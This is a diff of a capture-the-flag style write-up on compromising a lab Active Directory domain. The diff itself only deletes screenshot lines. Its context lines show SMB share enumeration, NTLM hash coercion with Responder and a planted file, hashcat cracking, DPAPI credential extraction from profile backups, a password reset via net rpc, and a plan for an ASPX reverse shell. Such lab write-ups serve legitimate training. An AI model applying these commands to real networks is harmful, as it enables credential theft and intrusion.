@@ -87,7 +87,6 @@ sudo tcpdump -i tun0 -w bind.pcap host 10.1.34.115 and port 389 &
 ./client_app
 ```
 
-![the client app connected to DC-CC](images/11-client-app.png)
 
 I went down a rabbit hole here first. I traced the binary with `strace`, `lsof`, and `ss` trying to work out where it connects, and all I found was it talking to itself over a unix socket (the `city_serv` process). Lesson learned, just capture the actual bind traffic on the tunnel instead of reversing the client.
 
@@ -138,7 +137,6 @@ nxc smb 10.1.34.115 -u clerk.john -p '<clerk_john_pass>' --shares
 ```
 
 ![bloodhound node for clerk.john](images/17-bloodhound-clerk.png)
-![nxc shares as clerk.john showing Uploads READ,WRITE](images/18-clerk-shares.png)
 
 **clerk.john has READ,WRITE on `Uploads`**. That share is the coercion surface.
 
@@ -153,7 +151,6 @@ impacket-smbclient city.local/clerk.john:'<clerk_john_pass>'@10.1.34.115
 
 Among the files is an email, `WriteAccess_Jon.Peters_DC-CC-Uploads.eml`. It is from Emma Hayes to Jon Peters saying the Uploads share is mapped as drive Z: on his workstation, that it is **actively edited by him**, that the file already in there is **Staff_Contacts.txt**, and that the share uses **NTLM auth with no password prompt**. That last line is the giveaway: drop a file that points at you and his box will authenticate to you.
 
-![the WriteAccess email explaining the Z drive and NTLM auth](images/19-eml.png)
 
 Here is where I wasted a lot of time. I generated the full `ntlm_theft` set and dumped all of it into Uploads. Responder was listening on tun0 with SMB on, the sim user was clearly active (I watched `Council_Draft.txt` grow every minute), and **nothing fired for half an hour**. On Server 2019 the `.scf` icon trick is dead and the `.url`/`.lnk` icon tricks are mitigated, so none of my generic payloads did anything. The sim does not browse the folder in Explorer, it only opens that one named file.
 
@@ -164,7 +161,6 @@ sudo responder -I tun0 -v
 nxc smb 10.1.34.115 -u clerk.john -p '<clerk_john_pass>' -M slinky -o NAME=Staff_Contacts SERVER=10.200.153.76
 ```
 
-![responder listening on tun0](images/20-responder.png)
 
 Within a couple of minutes Responder catches **jon.peters** as NTLMv2. Crack it.
 
@@ -172,7 +168,6 @@ Within a couple of minutes Responder catches **jon.peters** as NTLMv2. Crack it.
 hashcat -m 5600 jonpeters.hash /usr/share/wordlists/rockyou.txt
 ```
 
-![responder captures jon.peters NTLMv2 hash](images/21-jonpeters-capture.png)
 
 If yours stays silent, the two things to check are that your payload is literally called `Staff_Contacts` and that `smbd` is not squatting port 445 on your Kali (`sudo ss -tlnp | grep :445` should show responder, not samba).
 
@@ -208,7 +203,6 @@ smbclient //10.1.34.115/Backups -U 'city.local/nina.soto%<nina_soto_pass>'
 # prompt off ; recurse on ; mget *
 ```
 
-![smbclient pulling the WIM profile backups](images/25-backups-mget.png)
 
 Two WIM files come down, one for **clerk.john** and one for **sam.brooks**, plus some records and the Staff_Contacts file. Extract clerk.john's profile.
 
@@ -218,7 +212,6 @@ wimextract clerk.john_ProfileBackup_0729.wim 1 --dest-dir ./wim.out
 ```
 
 ![the two WIM profile backups on disk](images/26-wim-ls.png)
-![wimextract pulling the profile out of the WIM](images/27-wimextract.png)
 
 Find the DPAPI masterkey and the credential blob.
 
@@ -305,7 +298,6 @@ net rpc password "web_admin" "<web_new_pass>" -U 'city.local/emma.hayes%<emma_ha
 nxc smb 10.1.34.115 -u web_admin -p '<web_new_pass>'
 ```
 
-![net rpc password resetting web_admin](images/37-netrpc.png)
 
 Now build an ASPX reverse shell, serve it, and start a listener.
 
